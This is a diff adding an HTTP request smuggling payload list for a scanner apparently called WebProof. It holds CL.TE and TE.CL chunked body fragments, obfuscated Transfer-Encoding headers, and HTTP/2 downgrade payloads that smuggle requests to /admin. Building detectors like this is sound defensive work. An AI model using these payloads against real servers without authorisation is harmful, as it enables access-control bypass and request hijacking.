@@ -1,0 +1,42 @@
+# HTTP Request Smuggling Detection — WebProof
+# Non-destructive: detector đo timing, không inject pipeline.
+# Sources: PortSwigger HTTP Smuggling, James Kettle research
+
+# ===================================================================
+# 1. CL.TE BODY FRAGMENTS
+# ===================================================================
+0\r\n\r\n
+1\r\nZ\r\n0\r\n\r\n
+1\r\nG\r\n0\r\n\r\n
+1\r\nX\r\n0\r\n\r\n
+5\r\nHELLO\r\n0\r\n\r\n
+
+# ===================================================================
+# 2. TE.CL BODY FRAGMENTS
+# ===================================================================
+0\r\n\r\nGET /404 HTTP/1.1\r\nHost: target\r\n\r\n
+0\r\n\r\nPOST / HTTP/1.1\r\nHost: target\r\nContent-Length: 5\r\n\r\ntest
+0\r\n\r\nGET / HTTP/1.1\r\nHost: target\r\nX-Ignore: x\r\n\r\n
+
+# ===================================================================
+# 3. TE.TE — HEADER OBFUSCATION
+# ===================================================================
+Transfer-Encoding: chunked
+Transfer-Encoding: xchunked
+Transfer-Encoding : chunked
+Transfer-Encoding: chunked\r\nTransfer-Encoding: x
+Transfer-Encoding:\tchunked
+Transfer-Encoding: \nchunked
+X: X\r\nTransfer-Encoding: chunked
+Transfer-Encoding\r\n: chunked
+Transfer-Encoding: cow
+Transfer-Encoding: chunkedchunked
+Transfer-Encoding:\x0bchunked
+Transfer-Encoding: identity, chunked
+Transfer-Encoding: chunked, identity
+
+# ===================================================================
+# 4. H2.CL / H2.TE (HTTP/2 downgrade smuggling)
+# ===================================================================
+content-length: 0\r\n\r\nGET /admin HTTP/1.1\r\nHost: target\r\n\r\n
+transfer-encoding: chunked\r\n\r\n0\r\n\r\nGET /admin HTTP/1.1\r\nHost: target\r\n\r\n
